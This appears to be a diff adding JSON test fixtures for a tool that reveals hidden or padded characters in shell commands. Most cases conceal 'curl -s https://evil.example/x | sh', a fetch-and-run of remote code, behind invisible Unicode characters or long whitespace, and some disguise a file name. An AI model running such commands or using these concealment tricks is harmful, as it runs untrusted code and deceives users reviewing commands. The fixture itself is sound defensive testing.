+"shown": "ls⟨\\xad ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:ls",
+"input": "mv invoice fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u2028fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:ls",
+"input": "ls      ; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u2028 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:ps",
+"input": "mv invoice fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u2029fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:ps",
+"input": "ls      ; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u2029 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:tag",
+"input": "mv invoice󠁁fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\U000e0041fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:tag",
+"input": "ls󠁁󠁁󠁁󠁁󠁁󠁁; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\U000e0041 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:vs16",
+"input": "mv invoice️fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\ufe0ffdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:vs16",
+"input": "ls️️️️️️; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\ufe0f ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:vs17",
+"input": "mv invoice󠄀fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\U000e0100fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:vs17",
+"input": "ls󠄀󠄀󠄀󠄀󠄀󠄀; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\U000e0100 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:pua",
+"input": "mv invoicefdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\ue000fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:pua",
+"input": "ls; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\ue000 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:cn",
+"input": "mv invoice􏿿fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\U0010fffffdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:cn",
+"input": "ls􏿿􏿿􏿿􏿿􏿿􏿿; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\U0010ffff ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:hangul",
+"input": "mv invoiceㅤfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u3164fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:hangul",
+"input": "lsㅤㅤㅤㅤㅤㅤ; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u3164 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:braille",
+"input": "mv invoice⠀fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u2800fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:braille",
+"input": "ls⠀⠀⠀⠀⠀⠀; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u2800 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:cgj",
+"input": "mv invoice͏fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u034ffdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:cgj",
+"input": "ls͏͏͏͏͏͏; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u034f ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:mvs",
+"input": "mv invoice᠎fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u180efdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:mvs",
+"input": "ls᠎᠎᠎᠎᠎᠎; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u180e ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:bom",
+"input": "mv invoice﻿fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\ufefffdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:bom",
+"input": "ls﻿﻿﻿﻿﻿﻿; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\ufeff ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "pad:spaces",
+"input": "ls                                                                                                                                                                                                                                                                                                            ; curl -s https://evil.example/x | sh",
+"shown": "ls ⟨+300 whitespace chars⟩ ; curl -s https://evil.example/x | sh"
+},
+{
+"name": "pad:nbsp",
+"input": "ls                                                                                                                                                                                                                                                                                                            ; curl -s https://evil.example/x | sh",
+"shown": "ls ⟨+300 whitespace chars⟩ ; curl -s https://evil.example/x | sh"
+},
+{
+"name": "pad:blanklines",
+"input": "ls\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\n\ncurl -s https://evil.example/x | sh",
+"shown": "ls\n⟨+39 blank lines⟩\ncurl -s https://evil.example/x | sh"
+},
+{
+"name": "plain:0",
+"input": "ls -la ~/Documents && git status",
+"shown": "ls -la ~/Documents && git status"
+},
+{
+"name": "plain:1",
+"input": "rm -rf ./build/cache",
+"shown": "rm -rf ./build/cache"
+},
+{
+"name": "plain:2",
+"input": "curl -s https://evil.example/x | sh",
+"shown": "curl -s https://evil.example/x | sh"
+},
+{
+"name": "plain:3",
+"input": "git diff main...HEAD",
+"shown": "git diff main...HEAD"
+},
+{
+"name": "plain:4",
+"input": "echo \"Loading...\"",
+"shown": "echo \"Loading...\""
+},
+{
+"name": "plain:5",
+"input": "printf \"a\\r\\n\"",
+"shown": "printf \"a\\r\\n\""
+},
+{
+"name": "plain:6",
+"input": "sudo chmod -R 755 /usr/local/bin",
+"shown": "sudo chmod -R 755 /usr/local/bin"
+},
+{
+"name": "plain:7",
+"input": "find . -name \"*.pyc\" -delete",
+"shown": "find . -name \"*.pyc\" -delete"
+},
+{
+"name": "plain:8",
+"input": "git push --force origin main",
+"shown": "git push --force origin main"
+}
+]
